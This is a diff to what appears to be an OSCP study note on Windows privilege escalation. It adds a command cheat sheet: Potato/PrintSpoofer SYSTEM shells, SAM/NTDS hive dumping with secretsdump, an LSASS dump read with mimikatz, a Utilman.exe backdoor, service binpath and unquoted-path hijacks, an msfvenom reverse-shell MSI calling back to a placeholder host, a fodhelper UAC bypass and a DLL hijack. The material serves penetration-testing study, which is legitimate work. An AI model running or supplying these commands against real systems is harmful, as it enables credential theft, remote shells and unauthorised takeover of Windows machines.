@@ -1,12 +1,16 @@
 ---
 title: Windows privilege escalation techniques
-description: Validate Windows service, task, DLL, installer, token, and credential
-  paths
+description: Validate Windows service, task, DLL, installer, token, and credential paths
 tags:
   - oscp
   - techniques
   - windows
   - privilege-escalation
+  - tokens
+  - potato
+  - uac
+  - mimikatz
+  - secretsdump
 ---
 
 # Windows privilege escalation techniques
@@ -76,6 +80,113 @@ flowchart TD
 | `SeManageVolume`                         | Volume maintenance                  | Arbitrary file write → DLL hijack to SYSTEM             | [Priv2Admin](https://github.com/gtworek/Priv2Admin)                    |
 
 Use [[OSCP/Reference/Windows|Windows reference]] for command syntax and [[OSCP/06-Active-Directory/README|AD phase]] when directory permissions are part of the chain.
+
+## CLI — technique commands
+
+> **Placeholders:** `<ip>`/`<port>` = your callback, `<user>` = your low-priv account, `<svc>` = target service. Confirm every finding by hand before firing.
+
+### Automated enumeration (lead generation)
+
+```powershell
+.\winPEASx64.exe                                          # broad privesc triage
+powershell -ep bypass -c "Import-Module .\PowerUp.ps1; Invoke-AllChecks"
+```
+
+### SeImpersonate / SeAssignPrimaryToken → SYSTEM (Potato suite)
+
+```cmd
+PrintSpoofer64.exe -i -c cmd               REM interactive SYSTEM shell
+PrintSpoofer64.exe -c "C:\temp\rev.exe"    REM run a payload as SYSTEM
+GodPotato-NET4.exe -cmd "cmd /c whoami"    REM broad .NET coverage when PrintSpoofer fails
+```
+
+Service accounts (IIS `apppool`, MSSQL) almost always hold `SeImpersonate` — this is the top web/DB-shell escalation.
+
+### SeBackup / SeRestore → copy locked files, dump offline
+
+```cmd
+reg save HKLM\SAM    C:\temp\SAM
+reg save HKLM\SYSTEM C:\temp\SYSTEM
+robocopy /b C:\Windows\NTDS C:\temp ntds.dit   REM backup semantics bypass the file lock (on a DC)
+```
+
+```bash
+secretsdump.py -sam SAM -system SYSTEM LOCAL            # local accounts
+secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL      # domain hashes (DC)
+```
+
+### SeTakeOwnership → own a binary → SYSTEM shell at logon
+
+```cmd
+takeown /f C:\Windows\System32\Utilman.exe
+icacls C:\Windows\System32\Utilman.exe /grant <user>:F
+copy /y C:\Windows\System32\cmd.exe C:\Windows\System32\Utilman.exe
+REM at the lock screen press Win+U -> SYSTEM cmd
+```
+
+### SeDebug → dump LSASS
+
+```cmd
+procdump.exe -accepteula -ma lsass.exe lsass.dmp
+```
+
+```text
+mimikatz # sekurlsa::minidump lsass.dmp
+mimikatz # sekurlsa::logonpasswords
+```
+
+### Weak service permissions → repoint the binary
+
+```cmd
+accesschk.exe /accepteula -uwcqv "Users" *     REM services Users can modify
+sc qc <svc>                                     REM inspect binpath + start type
+sc config <svc> binpath= "cmd /c net localgroup administrators <user> /add"
+sc stop <svc> & sc start <svc>
+```
+
+Note the required space after `binpath=`.
+
+### Unquoted service path
+
+```cmd
+wmic service get name,pathname,startmode | findstr /i /v "C:\Windows\\"
+REM path C:\Program Files\My Svc\svc.exe -> plant "C:\Program Files\My.exe"
+copy rev.exe "C:\Program Files\My.exe"
+sc stop <svc> & sc start <svc>
+```
+
+### AlwaysInstallElevated → MSI as SYSTEM
+
+```cmd
+reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+```
+
+Both must be `0x1`, then:
+
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ip> LPORT=<port> -f msi -o evil.msi
+```
+
+```cmd
+msiexec /quiet /qn /i C:\temp\evil.msi
+```
+
+### UAC bypass (fodhelper) — medium-integrity admin → high integrity
+
+```cmd
+reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /d "cmd.exe" /f
+reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /v DelegateExecute /f
+fodhelper.exe
+```
+
+### DLL hijack
+
+```bash
+msfvenom -p windows/x64/exec CMD='net localgroup administrators <user> /add' -f dll -o hijack.dll
+```
+
+Drop `hijack.dll` under the writable search-path directory the privileged loader uses, then trigger it.
 
 ## Tools
 
